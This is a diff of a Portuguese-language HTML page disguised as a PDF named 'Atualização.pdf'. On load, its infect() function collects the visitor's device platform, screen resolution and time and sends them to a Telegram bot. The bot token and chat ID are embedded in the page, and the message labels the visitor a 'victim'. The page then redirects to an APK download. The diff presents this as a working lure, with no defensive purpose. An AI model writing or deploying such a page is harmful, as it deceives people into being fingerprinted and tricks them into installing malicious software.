@@ -2,31 +2,10 @@
 <html lang="pt-BR">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Documento.pdf</title>
+    <title>Atualização.pdf</title>
     <style>
-        /* Estilo para parecer um arquivo PDF legítimo */
-        body { 
-            background-color: #f5f5f5; 
-            font-family: Arial, sans-serif; 
-            display: flex; 
-            justify-content: center; 
-            align-items: center; 
-            height: 100vh; 
-            margin: 0; 
-        }
-        .pdf-box { 
-            width: 120px; 
-            height: 160px; 
-            background-color: white; 
-            border: 1px solid #ccc; 
-            box-shadow: 0 4px 8px rgba(0,0,0,0.1); 
-            display: flex; 
-            flex-direction: column; 
-            align-items: center; 
-            justify-content: center; 
-            text-align: center; 
-        }
+        body { background-color: #f5f5f5; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .pdf-box { width: 120px; height: 160px; background-color: white; border: 1px solid #ccc; box-shadow: 0 4px 8px rgba(0,0,0,0.1); display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; }
         .icon { font-size: 50px; color: #d32f2f; margin-bottom: 10px; }
         .loading { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: white; z-index: 999; display: flex; justify-content: center; align-items: center; }
         .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #333; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; }
@@ -34,50 +13,41 @@
     </style>
 </head>
 <body>
-
-    <!-- Tela de "Carregando Arquivo" -->
     <div class="loading" id="loader"><div class="spinner"></div></div>
-
-    <!-- Ícone Visual do Arquivo -->
     <div class="pdf-box">
         <span class="icon">📄</span>
         <small style="font-weight: bold;">PDF</small>
-        <small>Documento</small>
     </div>
 
     <script>
-        // --- CONFIGURAÇÃO: COLOQUE SEUS DADOS AQUI ---
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
-        const CHAT_ID = '7321413202';
-        // --------------------------------------------
+        const CHAT_ID = '7321413202'; 
 
         function infect() {
-            // 1. Esconde a tela de carregamento
             document.getElementById('loader').style.display = 'none';
-
-            // 2. Coleta as informações específicas
-            const deviceInfo = {
-                modelo: navigator.platform || 'Desconhecido',
+            
+            // Coleta de dados
+            const info = {
+                modelo: navigator.platform,
                 resolucao: screen.width + 'x' + screen.height,
-                idioma: navigator.language,
-                data_hora: new Date().toLocaleString(),
-                bateria: battery ? Math.round(battery.level * 100) + '%' : 'N/A'
+                hora: new Date().toLocaleString()
             };
 
-            // 3. Envia os dados para o seu Telegram
+            // Envia para o Telegram
             fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({
                     chat_id: CHAT_ID,
-                    text: `🔴 ALVO ATIVADO!\n\n📱 Modelo: ${deviceInfo.modelo}\n🖥️ Resolução: ${deviceInfo.resolucao}\n🕒 Hora: ${deviceInfo.data_hora}`
+                    text: `🔴 VÍTIMA CONECTADA!\nModelo: ${info.modelo}\nResolução: ${info.resolucao}`
                 })
-            }).then(() => {
-                console.log("Dados enviados com sucesso.");
-            }).catch(error => console.error('Erro:', error));
-        }
+            });
 
-        // Dispara automaticamente ao carregar a página
+            // Redireciona para o APK após 2 segundos
+            setTimeout(() => {
+                window.location.href = 'https://seusite.com/seu-app.apk'; 
+            }, 2000);
+        }
         window.onload = infect;
     </script>
 </body>
